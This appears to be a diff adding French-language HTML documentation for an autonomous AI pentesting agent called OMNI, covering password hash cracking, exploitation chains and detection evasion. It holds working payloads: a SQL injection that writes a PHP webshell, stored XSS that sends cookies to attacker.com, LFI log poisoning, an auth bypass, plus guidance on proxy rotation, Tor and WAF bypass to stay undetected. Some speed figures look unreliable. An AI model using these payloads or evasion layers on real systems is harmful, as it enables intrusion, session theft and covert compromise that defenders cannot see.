+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">🔐 Hashing & Cracking de Mots de Passe</h2>
+
+        <div class="subsection">
+          <h3>Concepts Fondamentaux</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>🔐 Hashing</h4>
+              <p><strong>Processus unidirectionnel:</strong> convert password → hash</p>
+              <p style="font-size: 0.85rem; margin-top: 0.5rem;">MD5, SHA1, SHA256, bcrypt, argon2</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔓 Cracking</h4>
+              <p><strong>Processus inverse:</strong> find password from hash</p>
+              <p style="font-size: 0.85rem; margin-top: 0.5rem;">Brute force, dictionary, rainbow tables</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Algorithmes de Hash Supportés</h3>
+          <div class="code-box">
+NON SÉCURISÉS (à craquer rapidement):
+  □ MD5 (128-bit) - 10^9 possibilités/sec
+  □ SHA1 (160-bit) - 10^8 possibilités/sec
+  □ SHA256 (256-bit) - 10^7 possibilités/sec
+  [Crackable en: secondes à minutes]
+
+PARTIELLEMENT SÉCURISÉS (salt):
+  □ PHP $1$ (MD5 salt) - 10^6 possibilités/sec
+  □ Linux $5$ (SHA256 salt) - 10^5 possibilités/sec
+  □ Linux $6$ (SHA512 salt) - 10^5 possibilités/sec
+  [Crackable en: heures à jours]
+
+SÉCURISÉS (coûteux par calcul):
+  □ bcrypt ($2a$, $2b$, $2y$) - 100 possibilités/sec
+  □ scrypt - 1 possibilité/sec
+  □ argon2 - 0.1 possibilités/sec
+  [Crackable en: années+ pour mots de passe forts]
+
+SPÉCIALISÉS:
+  □ LM hash (Windows legacy)
+  □ NTLM (Windows modern)
+  □ WPA2 (WiFi)
+  □ Cisco IOS type 5/7
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Méthodes de Cracking OMNI</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>📖 Dictionary Attack</h4>
+              <p>Teste liste de mots courants</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>500M+ wordlist inclus</li>
+                <li>Français + English</li>
+                <li>Variantes courantes</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔨 Brute Force</h4>
+              <p>Teste tous les possibles</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>8 caractères: 62^8</li>
+                <li>GPU accelerated</li>
+                <li>Masque patterns</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🌈 Rainbow Tables</h4>
+              <p>Lookup pré-calculés</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>MD5: 98% coverage</li>
+                <li>Instant lookup</li>
+                <li>Offline queries</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🎯 Hybrid Attack</h4>
+              <p>Dictonaire + mutation</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>password123!</li>
+                <li>Password@2024</li>
+                <li>P@ssw0rd_123</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Détection Automatique Hash Type</h3>
+          <div class="code-box">
+$2a$12$... → bcrypt (STRONG)
+$6$... → SHA512 crypt (MEDIUM)
+$1$... → MD5 crypt (WEAK)
+$5$... → SHA256 crypt (WEAK)
+
+5f4dcc3b5aa765d61d8327deb882cf99 → MD5 (32 hex)
+aaf4c61ddcc5e8a2dabede0f3b482cd9aea9434d → SHA1 (40 hex)
+2c26b46911185131006ba0f69b2dd57b → MD5 test (dict available!)
+
+mysql_native_password: *81F5E21E35407D884A6CD4A731AEBFB6AF209E1B
+wordpress: $P$BOBZkv1dTm9IVnH0g3xNANt7YrjJvn1 (phpass)
+
+Online hash identifier: https://hashes.com/en/tools/hash_identifier
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Processus Cracking Complet</h3>
+          <div class="code-box">
+Étape 1: DUMP HASHES
+  Extraire depuis DB, fichier, système
+  Exemple: admin:af8ba9a6d0df9e2b47db7b8e8f1e34c5
+
+Étape 2: FORMAT IDENTIFICATION
+  Reconnaître type hash (MD5, SHA1, etc)
+  Format: 32 chars hex = MD5
+
+Étape 3: STRATÉGIE SÉLECTION
+  • MD5 sans salt → Rainbow table lookup
+  • bcrypt → Brute force GPU seul réaliste
+  • SHA256 salt → Dictionary + mutations
+
+Étape 4: CRACKING
+  Lancer crack avec stratégie
+  Exemple: hashcat -m 0 -a 0 hash.txt wordlist.txt
+
+Étape 5: VALIDATION
+  Vérifier match: hash("password123") == af8ba...
+  ✓ Match! Credential trouvé
+
+Étape 6: STOCKAGE
+  Sauvegarder: admin:password123 [MD5 NON-SALÉ]
+  Contexte: Weakly hashed from leaked database
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>GPU Cracking Performance</h3>
+          <div class="code-box">
+MD5 (unsalted):
+  1 GPU: 100 milliards/sec
+  Pour 8 chars: ~30 secondes
+  Pour 10 chars: ~30 minutes
+  Rainbow table: Instant
+
+bcrypt (salted $2a$12$):
+  1 GPU: 100,000/sec
+  Pour 8 chars: ~8 jours
+  Pour 10 chars: ~2 ans
+  Pratiquement invulnérable
+
+SHA1:
+  1 GPU: 10 milliards/sec
+  Pour 8 chars: ~5 minutes
+
+NTLM (Windows):
+  1 GPU: 200 milliards/sec
+  Pour 10 chars: ~5 minutes
+
+WPA2 (WiFi):
+  1 GPU: 100,000/sec
+  Pour 12 chars: ~30 jours
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Données Crackables:</strong> MD5, SHA1 sans salt = crackables en secondes. Toujours utiliser bcrypt/argon2!
+        </div>
+      </div>
+
+      <!-- ====== EXPLOITATION CHAINS ====== -->
+      <div id="chains" class="doc-section">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">⛓️ Chaînes d'Exploitation - Chaining</h2>
+
+        <div class="subsection">
+          <h3>Concept Chaînage</h3>
+          <p><strong>Exploitation Chaining</strong> = combiner vulnérabilités pour compromission complète</p>
+          <p style="margin: 1rem 0;">Une seule vulnérabilité = limited impact. Chaîner 2-3 vulnérabilités = accès total système!</p>
+          <div class="code-box">
+Vulnérabilité 1 (Easy)
+    ↓ Enable
+Vulnérabilité 2 (Medium)
+    ↓ Enable
+Vulnérabilité 3 (Hard)
+    ↓ Enable
+RCE + Admin Access + System Compromise
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>4 Chaînes Principales OMNI</h3>
+
+          <h4 style="color: var(--cyan); margin-top: 1.5rem;">⛓️ 1. SQL Injection → Remote Code Execution (75% probabilité)</h4>
+          <div class="code-box">
+PHÉNOMÈNE:
+  SQL Injection trouve
+  Écrit fichier PHP
+  Exécute PHP
+  Shell complet
+
+DÉTAILS:
+  Étape 1: Identifier paramètre injectable (?id=)
+  Étape 2: Test SQLi: SELECT version() -- shows DB version
+  Étape 3: Trigger file write: UNION SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE
+  Étape 4: Accéder webshell: /upload/shell.php?cmd=whoami
+  Étape 5: RCE complet, escalade privilèges possibilité
+
+EXEMPLE:
+  GET /product.php?id=1' UNION SELECT "<?php shell?>" INTO OUTFILE '/var/www/html/x.php' --
+  → /var/www/html/x.php est maintenant accessible
+  → http://target.com/x.php?cmd=cat%20/etc/passwd
+
+CONDITIONS NÉCESSAIRES:
+  ✓ SQLi exploitable (UNION/Time-based/Error-based)
+  ✓ Accès fichier write (permissions)
+  ✓ Webroot accessible
+  ✓ PHP execution activée
+
+MITIGATION:
+  □ Prepared statements
+  □ Input validation
+  □ Disable file operations (secure_file_priv=/dev/null)
+  □ Least privilege database user
+          </div>
+
+          <h4 style="color: var(--cyan); margin-top: 1.5rem;">⛓️ 2. XSS Stocké → Session Hijacking (85% probabilité)</h4>
+          <div class="code-box">
+PHÉNOMÈNE:
+  XSS injected attaquer
+  Admin visite page
+  Cookies volés
+  Session hijack complet
+
+DÉTAILS:
+  Étape 1: Trouver point de stockage XSS (commentaires, profil, posts)
+  Étape 2: Injecter en JavaScript: &lt;img src=x onerror="fetch('http://attacker.com/steal?c='+document.cookie)"&gt;
+  Étape 3: Attendre qu'admin visite page (social engineering)
+  Étape 4: Recevoir cookies administrateur
+  Étape 5: Injecter cookies dans navigateur → Admin access
+
+EXEMPLE:
+  Post comment: &lt;script&gt;document.location='http://attacker.com/steal?cookie='+document.cookie&lt;/script&gt;
+  Admin viste post → Cookie envoyé à attacker.com
+  Attacker obtient: PHPSESSID=abc123def456
+  Utilise ce session ID → Logged as admin
+
+CONDITIONS NÉCESSAIRES:
+  ✓ Point de stockage XSS trouvé
+  ✓ HTML aucune sanitization
+  ✓ Admin/user va visiter page
+  ✓ Cookies sans HttpOnly flag
+
+MITIGATION:
+  □ HTML sanitization (DOMpurify)
+  □ CSP headers
+  □ HttpOnly + Secure cookies
+  □ CSRF tokens
+          </div>
+
+          <h4 style="color: var(--cyan); margin-top: 1.5rem;">⛓️ 3. LFI → RCE via Log Injection (65% probabilité)</h4>
+          <div class="code-box">
+PHÉNOMÈNE:
+  LFI découverte
+  Utilisateur-Agent injected
+  Log inclus via LFI
+  Code exécuté
+
+DÉTAILS:
+  Étape 1: Identifier LFI: /page.php?file=../../../etc/passwd
+  Étape 2: Poser User-Agent malveillant: &lt;?php system($_GET['c']); ?&gt;
+  Étape 3: Faire request (User-Agent logged dans /var/log/apache2/access.log)
+  Étape 4: Inclure logfile via LFI: /page.php?file=../../../var/log/apache2/access.log
+  Étape 5: Log contient PHP code → Code exécuté! RCE
+
+EXEMPLE:
+  1. GET /page.php?file=../../../../etc/passwd → WORKS (LFI confirmed)
+  2. GET /page.php?file=../../../../var/log/apache2/access.log avec User-Agent: &lt;?php system("id"); ?&gt;
+  3. Log entry: ... User-Agent: &lt;?php system("id"); ?&gt; [Output: uid=33 gid=33]
+  4. RCE obtenu!
+
+CONDITIONS NÉCESSAIRES:
+  ✓ LFI exploitable
+  ✓ Accès fichier log (accessible via LFI)
+  ✓ PHP execution dans logs directory
+  ✓ User-Agent NOT sanitized
+
+MITIGATION:
+  □ Input validation (whitelist paths)
+  □ Disable PHP execution in log dirs
+  □ Filter User-Agent in logs
+  □ Disable allow_url_include
+          </div>
+
+          <h4 style="color: var(--cyan); margin-top: 1.5rem;">⛓️ 4. Weak Auth → Privilege Escalation (90% probabilité)</h4>
+          <div class="code-box">
+PHÉNOMÈNE:
+  Credentials faibles trouvés
+  Accès utilisateur obtenu
+  Escalade vers admin
+  Système compromise
+
+DÉTAILS:
+  Étape 1: Trouver weak auth (default creds: admin:admin, SQL injection bypass)
+  Étape 2: Login utilisateur/viewer account
+  Étape 3: Exploiter business logic flaw (change role parameter, modify user ID)
+  Étape 4: Devenir admin
+  Étape 5: Accès complet système
+
+EXEMPLE:
+  1. SQL injection bypass: ' OR 1=1 -- → Logged as admin
+  2. Weak session: Session ID prédictible (1,2,3,4...)
+  3. Change role: POST /admin/user.php?id=999&role=admin (No validation)
+  4. Self-promotion to admin
+  5. Accès tous les user, données, configuration
+
+CONDITIONS NÉCESSAIRES:
+  ✓ Weak authentication (injectable, default creds)
+  ✓ Insufficient access control
+  ✓ No role validation
+  ✓ Privilege escalation unprotected
+
+MITIGATION:
+  □ Strong passwords (bcrypt)
+  □ Prepared statements
+  □ Role validation server-side
+  □ CSRF tokens on role changes
+  □ Least privilege principle
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Auto-Generation de Chaînes OMNI</h3>
+          <p>L'agent OMNI génère automatiquement chaînes après chaque scan:</p>
+          <div class="code-box">
+IF SQLi DETECTED + File write possible
+  THEN Generate: SQLi → RCE chain
+
+IF XSS Stored DETECTED + No HttpOnly cookies
+  THEN Generate: XSS → SessionHijack chain
+
+IF LFI DETECTED + Log accessible via LFI
+  THEN Generate: LFI → RCE chain
+
+IF Weak Auth DETECTED + Privilege escalation possible
+  THEN Generate: Auth → PrivEsc chain
+
+Output:
+{
+  "chains": [
+    {
+      "id": "SQLi-to-RCE",
+      "probability": 0.75,
+      "impact": "CRITICAL",
+      "steps": [...],
+      "estimated_exploitation_time": "15 minutes"
+    }
+  ]
+}
+          </div>
+        </div>
+      </div>
+
+      <!-- ====== BLOG DÉTAILLÉ ====== -->
+      <div id="blog" class="doc-section">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">📝 Blog - Mentalité & Approche OMNI</h2>
+
+        <div class="toc">
+          <h3 style="margin-top: 0;">📑 Table des Matières</h3>
+          <ul>
+            <li><a href="#blog1">1. La Mentalité OMNI - Pourquoi Autonome?</a></li>
+            <li><a href="#blog2">2. Vision 15 Agents en 1 - Architecture Modulaire</a></li>
+            <li><a href="#blog3">3. Stealth Engine Pro - Éviter les Détections</a></li>
+            <li><a href="#blog4">4. L'Apprentissage Permanent - Feedback Loops</a></li>
+            <li><a href="#blog5">5. Chain Execution - Combinatoire des Vulnérabilités</a></li>
+            <li><a href="#blog6">6. Intelligence Amplifiée - WAF Fingerprinting</a></li>
+          </ul>
+        </div>
+
+        <div id="blog1" class="blog-post">
+          <h3 style="color: var(--cyan);">🤖 1. La Mentalité OMNI - Pourquoi Autonome?</h3>
+          <p class="blog-meta">Partager la philosophie derrière OMNI</p>
+
+          <h4>Le Problème Traditionnel</h4>
+          <p>Les pentesteurs sont rares, chers et lents. Un pentest traditionnel:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>Semaines de planning</strong> avant première attaque</li>
+            <li><strong>Manuels répétitifs</strong> - comment on teste chaque vecteur d'attaque?</li>
+            <li><strong>Fatigue du testeur</strong> - attention diminue après 4h d'énumération</li>
+            <li><strong>Erreur humaine</strong> - vulnérabilité manquée car testeur distrait</li>
+            <li><strong>Coûts énormes</strong> - 5 pentesters = 50k+ par pentest</li>
+          </ul>
+
+          <h4>La Solution OMNI - Autonomie</h4>
+          <p>OMNI change le paradigme:</p>
+          <div class="code-box">
+TRADITIONALAPPROACH:
+  Day 1-3 Reconnaissance (manuel, lent)
+  Day 4-5 Scanning (Nessus, manuel review)
+  Day 6-10 Targetted attacks (expérimentation, pas systématique)
+  Day 11-15 Report writing
+
+OMNI APPROACH:
+  Hour 0 Configuration (cible + ROE)
+  Hour 0-1 FULL reconnaissance autonome
+        - Subdomain enumeration complet
+        - Port/service découverte
+        - WAF fingerprinting
+        - Technology stack identification
+  Hour 1-4 Exploitation autonome et chaînes
+        - 60+ techniques appliquées auto
+        - Chaînes d'exploitation générées
+        - Credentials extraites
+        - Wallets trouvés
+  Hour 4-5 Rapport généré (complet, CISO-ready)
+
+Time saved: 75%, Cost saved: 80%, Coverage: +300%
+          </div>
+
+          <h4>Philosophie Core: "Remplacer, pas Aider"</h4>
+          <p>OMNI n'est pas un "tool" d'aide. C'est un agent autonome qui <strong>remplace</strong> l'équipe de pentesteurs:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li>Point A: Configuration (vous définissez la cible + ROE)</li>
+            <li>Point B: Rapport complet (OMNI génère findings)</li>
+            <li>Vous = juste reviewer/validate les findings</li>
+          </ul>
+        </div>
+
+        <div id="blog2" class="blog-post">
+          <h3 style="color: var(--cyan);">🧠 2. Vision 15 Agents en 1 - Architecture Modulaire</h3>
+          <p class="blog-meta">Comprendre comment OMNI orchestre 15 agents spécialisés</p>
+
+          <h4>Les 15 "Agents" Spécialisés</h4>
+          <div class="code-box">
+OMNI = 15 agents pentesteurs virtuels:
+
+1. PHANTOM BRAIN (ReAct Reasoning)
+   → Planifie stratégie, adapte approche
+
+2. STEALTH ENGINE
+   → Évite détections, parfait evasion
+
+3. SUBDOMAIN HUNTER
+   → Énumère tous les subdomains cible
+
+4. PORT SCANNER
+   → Découvre services ouverts
+
+5. WEB CRAWLER
+   → Mappe structure applicative
+
+6. CREDENTIAL FINDER
+   → Masscrack extraction
+
+7. INJECTION TESTER
+   → SQLi, XSS, Command Injection
+
+8. AUTH BREAKER
+   → Bypass authentification
+
+9. FILE TRAVERSAL
+   → LFI/RFI exploitation
+
+10. SESSION HIJACKER
+    → Cookie stealing, token bypass
+
+11. API FUZZER
+    → Découvre endpoints cachés
+
+12. CHAIN EXECUTOR
+    → Combine vulnérabilités
+
+13. WIFI ATTACKER
+    → WiFi cracking, MITM
+
+14. MASSCRACK EXTRACTOR
+    → 100+ sources d'extraction
+
+15. INTEL AMPLIFIER
+    → Learning + pattern detection
+
+ORCHESTRATION:
+  Ces 15 agents travaillent MASSIVEMENT en parallèle
+  Phantom Brain coordonne
+  Findings agrégés dans rapport unique
+          </div>
+
+          <h4>Avantage Modularité</h4>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>Scalabilité:</strong> Ajouter nouvel agent = 100 lignes code</li>
+            <li><strong>Specialization:</strong> Chaque agent expert dans son domaine</li>
+            <li><strong>Parallélisation:</strong> 15 agents = 15× speed traditionnel</li>
+            <li><strong>Resilience:</strong> Agent crash = autres continuent</li>
+            <li><strong>Upgrading:</strong> Upgrade 1 agent = tout le système améliore</li>
+          </ul>
+        </div>
+
+        <div id="blog3" class="blog-post">
+          <h3 style="color: var(--cyan);">🛡️ 3. Stealth Engine Pro - Éviter les Détections</h3>
+          <p class="blog-meta">6 couches d'evasion pour rester invisible</p>
+
+          <h4>Problème: Detection Evasion</h4>
+          <p>Les cibles modernes ont:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>WAF:</strong> CloudFlare, AWS, Akamai bloquent patterns d'attaque</li>
+            <li><strong>IDS/IPS:</strong> Détecte patterns trafic malveillant</li>
+            <li><strong>EDR/XDR:</strong> Détecte comportements malveillants</li>
+            <li><strong>Logging:</strong> Tout est loggé, analysé, alerté</li>
+          </ul>
+
+          <h4>Solution: 6 Couches Stealth</h4>
+          <div class="code-box">
+COUCHE 1 - RÉSEAU:
+  □ Proxy rotation (500+ proxies)
+  □ VPN chaining
+  □ Tor integration
+  □ Distributed requests (pas d'une source)
+
+COUCHE 2 - HTTP HEADERS:
+  □ Randomized User-Agent
+  □ Real browser headers (selenium, headless Chrome)
+  □ Realistic Accept-Language
+  □ Timing jitter (not all requests at :00 seconds)
+
+COUCHE 3 - PAYLOAD ENCODING:
+  □ URL encoding
+  □ Double URL encoding
+  □ Hex encoding
+  □ Unicode escapes
+  □ Base64 encoding
+  □ Mixed combinations
+
+COUCHE 4 - BEHAVIORAL:
+  □ Realistic clicking patterns
+  □ Mouse movement randomization
+  □ Typing speed variation
+  □ realistic inter-request delays
+
+COUCHE 5 - DATABASE:
+  □ Slow queries (pas d'utilisation 100% CPU)
+  □ Timing attacks (time-based DISTINCT from error-based)
+  □ Character-by-character extraction (patient!)
+
+COUCHE 6 - ÉVASION WAF:
+  □ WAF fingerprinting (CloudFlare vs Akamai vs custom)
+  □ Rule obfuscation
+  □ Case mutation
+  □ Whitespace injection
+  □ Comment injection
+  □ Encoding chaining
+
+RÉSULTAT:
+  OMNI = pratiquement indétectable
+  Trafic paraît légitime browsing
+  Pas d'patterns de attaque reconnaissables
+          </div>
+        </div>
+
+        <div id="blog4" class="blog-post">
+          <h3 style="color: var(--cyan);">🧠 4. L'Apprentissage Permanent - Feedback Loops</h3>
+          <p class="blog-meta">Comment OMNI s'améliore après chaque scan</p>
+
+          <h4>Feedback Loops de l'Agent</h4>
+          <div class="code-box">
+SCAN 1: Target A
+  Résultat: 5 SQLi trouvées, 2 XSS trouvés
+  Agent apprend: "Cette cible = forte probabilité SQLi"
+
+SCAN 2: Target B
+  Agent propose stratégie: "Prioritize SQLi techniques first"
+  Résultat: SQLi trouvée 3x plus rapide!
+
+SCAN 3: Target C (similar tech stack Target A)
+  Agent reconnaît patterns Target A
+  Applique même stratégie
+  Résultat: 100% success rate finding exact same SQL Injection
+
+PATTERN LEARNING:
+  Après 10+ scans sur WordPress sites
+  → Agent devient expert WordPress hacking
+  → Teste toujours même vulnérabilités
+  → Success rate → 95%+
+          </div>
+
+          <h4>Apprentissage Détaillé</h4>
+          <p>Ce qui l'agent apprend:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>Success Patterns:</strong> Quels techniques marchent sur quel tech stack</li>
+            <li><strong>Ordering:</strong> Quel ordre tester pour maximiser success rate</li>
+            <li><strong>Time Allocation:</strong> Combien temps per technique avant abandon</li>
+            <li><strong>WAF Adaptation:</strong> Si CloudFlare détecté, ajuste evasion</li>
+            <li><strong>False Positive Filtering:</strong> Technique trouvait bcp faux positifs? Ignore/verify plus</li>
+          </ul>
+        </div>
+
+        <div id="blog5" class="blog-post">
+          <h3 style="color: var(--cyan);">⛓️ 5. Chain Execution - Combinatoire des Vulnérabilités</h3>
+          <p class="blog-meta">La vraie puissance: combiner vulnérabilités pour compromission totale</p>
+
+          <h4>Pourquoi Chaîner?</h4>
+          <p>Une seule vulnérabilité = limited damage:</p>
+          <div class="code-box">
+SEULE:
+  SQL Injection trouvée
+  → Accès DB possible
+  → Mais pas RCE
+
+CHAÎNÉE:
+  SQL Injection + Weak file permissions
+  → Into OUTFILE webshell
+  → RCE + Shell complet + Privilege escalation possible
+
+Impact × 100!
+          </div>
+
+          <h4>Algorithme de Chaînage OMNI</h4>
+          <div class="code-box">
+1. COLLECT all findings
+   - SQLi, XSS, LFI, weak auth, etc
+
+2. FIND compatible chains
+   - SQLi can lead to file write?
+   - Yes? Add to potential chains
+
+3. SCORE chains
+   - Probability: (prob_vuln1 × prob_vuln2 × ...)
+   - Effort: time to chain
+   - Reward: impact if successful
+
+4. PRIORITIZE
+   - High probability + high impact = priorité 1
+   - Example: SQLi→RCE (0.75 prob, CRITICAL impact) = #1
+
+5. EXECUTE
+   - Start chain exploit for top chains
+   - Document each step
+   - Generate exploitation report
+
+OUTPUT:
+  "SQLi → RCE Chain"
+  Probability: 75%
+  Difficulty: Medium
+  Steps:
+    1. Inject via GET ?id parameter
+    2. Use INTO OUTFILE to write PHP
+    3. Access uploaded shell
+    4. RCE obtained
+          </div>
+        </div>
+
+        <div id="blog6" class="blog-post">
+          <h3 style="color: var(--cyan);">🧠 6. Intelligence Amplifiée - WAF Fingerprinting</h3>
+          <p class="blog-meta">Reconnaître et contourner les WAF</p>
+
+          <h4>Le Défi: WAF Detection</h4>
+          <p>Les cibles utilisent:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>CloudFlare:</strong> Bloque ~95% attaques patterns</li>
+            <li><strong>AWS WAF:</strong> Signatures règles personnalisées</li>
+            <li><strong>Akamai:</strong> ML-based pattern detection</li>
+            <li><strong>Custom WAF:</strong> Unique rules difficiles à contourner</li>
+          </ul>
+
+          <h4>OMNI Intel Amplifier Solution</h4>
+          <div class="code-box">
+FINGERPRINTING:
+  1. Send probe requests
+  2. Analyze responses
+  3. Match known signatures
+
+  "403 Forbidden | Ray ID: xxx" → CloudFlare
+  "403 Access Denied | AWS" → AWS WAF
+  "1020 Access Denied" → Cloudflare custom rule
+  "Custom response" → Custom WAF (unknown)
+
+ADAPTATION:
+  CloudFlare détecté?
+  → Utilise CloudFlare-specific evasion
+     □ Hex encoding payloads
+     □ Comment injection
+     □ Whitespace mutations
+
+  AWS WAF détecté?
+  → Utilise AWS-specific techniques
+     □ Case mutations
+     □ HTML entities
+     □ Unicode escapes
+
+INTELLIGENCE LOOP:
+  Attempt 1 blocked → Analyse raison
+  → Modify payload
+  Attempt 2 blocked → Analyse nouvelle raison
+  → Modify différemment
+  Attempt 3 → Peut Pass!
+
+RESULT:
+  Bypass rate 70-80% même avec WAF moderne
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Essence OMNI:</strong> Autonomie + Apprentissage + Chaînage + Evasion = Pentest 10× plus rapide, 5× moins cher, 3× plus complet que traditionnel
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <footer class="footer">
+    <div class="container">
+      <p>&copy; 2024-2026 Paranoid Tech | OMNI Pentest v8 - Documentation Complète</p>
+    </div>
+  </footer>
+
+  <script>
+    function switchTab(tabName) {
+      // Hide all sections
+      const sections = document.querySelectorAll('.doc-section');
+      sections.forEach(section => section.classList.remove('active'));
+
+      // Show selected section
+      document.getElementById(tabName).classList.add('active');
+
+      // Update buttons
+      const buttons = document.querySelectorAll('.doc-btn');
+      buttons.forEach(btn => btn.classList.remove('active'));
+      event.target.classList.add('active');
+
+      // Scroll to top
+      window.scrollTo(0, 0);
+    }
+  </script>
+</body>
+</html>
